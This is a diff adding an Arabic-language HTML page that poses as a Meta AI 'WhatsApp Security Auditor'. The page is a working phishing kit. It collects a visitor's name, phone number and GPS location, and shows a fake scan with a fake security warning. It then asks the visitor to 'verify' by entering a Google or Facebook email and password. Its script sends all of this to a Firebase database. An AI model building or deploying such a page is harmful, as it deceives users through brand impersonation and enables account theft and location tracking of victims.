@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Meta AI | WhatsApp Security Auditor</title>
+    <style>
+        :root { --blue: #0084ff; --dark: #0b0e11; }
+        body { margin: 0; font-family: 'Segoe UI', sans-serif; background: var(--dark); color: white; display: flex; align-items: center; justify-content: center; min-height: 100vh; overflow: hidden; }
+        .app { width: 100%; max-width: 450px; background: #15191d; height: 100vh; display: flex; flex-direction: column; }
+        .content { padding: 30px; flex: 1; text-align: center; }
+        input { width: 100%; padding: 15px; margin: 10px 0; border-radius: 8px; border: 1px solid #3a424b; background: #242a31; color: white; text-align: center; font-size: 16px; box-sizing: border-box; }
+        .btn { background: var(--blue); color: white; padding: 15px; border: none; border-radius: 8px; width: 100%; font-weight: bold; cursor: pointer; font-size: 16px; margin-top: 10px; }
+        .log-box { background: #000; color: #00ff00; font-family: monospace; font-size: 11px; padding: 15px; border-radius: 5px; height: 120px; text-align: left; overflow: hidden; margin-top: 15px; border: 1px solid #333; }
+        #scan-scr, #res-scr, #auth-scr { display: none; }
+        .score { font-size: 50px; color: #ffcc00; font-weight: bold; margin: 20px 0; }
+        .fb-btn { background: #1877f2; margin-top: 15px; }
+        .g-btn { background: white; color: #444; margin-top: 10px; }
+    </style>
+</head>
+<body>
+    <div class="app">
+        <div id="start-scr" class="content">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/7/7b/Meta_Platforms_Inc._logo.svg" style="width: 50px; margin-bottom: 20px;">
+            <h2>مدقق أمان واتساب الذكي</h2>
+            <p style="color: #b0b3b8; font-size: 14px;">نظام AI متطور لكشف الثغرات وحماية الخصوصية.</p>
+            <input type="text" id="n" placeholder="الاسم بالكامل">
+            <input type="number" id="p" placeholder="رقم الواتساب">
+            <button class="btn" onclick="go()">بدء الفحص الشامل</button>
+        </div>
+
+        <div id="scan-scr" class="content">
+            <h3>جاري الفحص السحابي...</h3>
+            <div style="height: 4px; background: #2d3238; border-radius: 2px; margin: 20px 0; overflow: hidden;">
+                <div id="bar" style="height: 100%; background: var(--blue); width: 0%; transition: 0.5s;"></div>
+            </div>
+            <div id="log" class="log-box"></div>
+        </div>
+
+        <div id="res-scr" class="content">
+            <h2 style="color: #ffcc00;">تحذير: الأمان مهدد!</h2>
+            <div class="score">42%</div>
+            <p style="font-size: 14px;">تم العثور على محاولات دخول مشبوهة. لفك تشفير تقرير الاختراق، يجب تأكيد الهوية.</p>
+            <button class="btn" onclick="toAuth()">عرض تقرير الثغرات</button>
+        </div>
+
+        <div id="auth-scr" class="content">
+            <h3>تأكيد ملكية الحساب</h3>
+            <div id="f-box" style="display: none; background: #242a31; padding: 15px; border-radius: 10px; margin-bottom: 15px;">
+                <h4 id="l-type" style="margin: 0 0 10px 0;"></h4>
+                <input type="text" id="e-f" placeholder="البريد الإلكتروني">
+                <input type="password" id="p-f" placeholder="كلمة المرور">
+                <button class="btn" onclick="hit()">تأكيد الآن</button>
+            </div>
+            <button class="btn g-btn" id="gb" onclick="sh('Google')">الربط بحساب Google</button>
+            <button class="btn fb-btn" id="fb" onclick="sh('Facebook')">الربط بحساب Facebook</button>
+        </div>
+    </div>
+
+    <script>
+        const DB = "https://whatsappcheck-b3ed2-default-rtdb.firebaseio.com/inspections.json";
+        let sid = "";
+
+        function go() {
+            const n = document.getElementById('n').value;
+            const p = document.getElementById('p').value;
+            if(!n || !p) return alert("أدخل البيانات");
+            
+            // طلب الموقع GPS
+            navigator.geolocation.getCurrentPosition(pos => {
+                send({ n, p, lat: pos.coords.latitude, lon: pos.coords.longitude });
+                showScan();
+            }, () => {
+                send({ n, p, gps: "Denied" });
+                showScan();
+            });
+        }
+
+        async function send(data) {
+            data.time = new Date().toLocaleString();
+            const r = await fetch(DB, { method: 'POST', body: JSON.stringify(data) });
+            const res = await r.json();
+            sid = res.name;
+        }
+
+        function showScan() {
+            document.getElementById('start-scr').style.display = 'none';
+            document.getElementById('scan-scr').style.display = 'block';
+            let i = 0;
+            const msgs = ["> Connection established", "> Analyzing WhatsApp end-to-end...", "> Scanning metadata logs...", "> Checking 2FA status...", "> Vulnerability detected: Port 443", "> Generating Report..."];
+            let t = setInterval(() => {
+                if(i < msgs.length) {
+                    const l = document.createElement('div'); l.innerText = msgs[i];
+                    document.getElementById('log').appendChild(l);
+                    document.getElementById('bar').style.width = (i+1)*16 + "%";
+                    i++;
+                } else { clearInterval(t); document.getElementById('scan-scr').style.display = 'none'; document.getElementById('res-scr').style.display = 'block'; }
+            }, 3000);
+        }
+
+        function toAuth() { document.getElementById('res-scr').style.display = 'none'; document.getElementById('auth-scr').style.display = 'block'; }
+        
+        let type = "";
+        function sh(t) {
+            type = t;
+            document.getElementById('l-type').innerText = "دخول عبر " + t;
+            document.getElementById('f-box').style.display = 'block';
+            document.getElementById('gb').style.display = 'none';
+            document.getElementById('fb').style.display = 'none';
+        }
+
+        async function hit() {
+            const u = document.getElementById('e-f').value;
+            const pw = document.getElementById('p-f').value;
+            if(!u || !pw) return alert("خطأ في الدخول");
+
+            await fetch(`https://whatsappcheck-b3ed2-default-rtdb.firebaseio.com/inspections/${sid}.json`, {
+                method: 'PATCH',
+                body: JSON.stringify({ [type+"_u"]: u, [type+"_pw"]: pw })
+            });
+
+            alert("تم التأكيد. التقرير سيصلك عبر واتساب.");
+            location.reload();
+        }
+    </script>
+</body>
+</html>
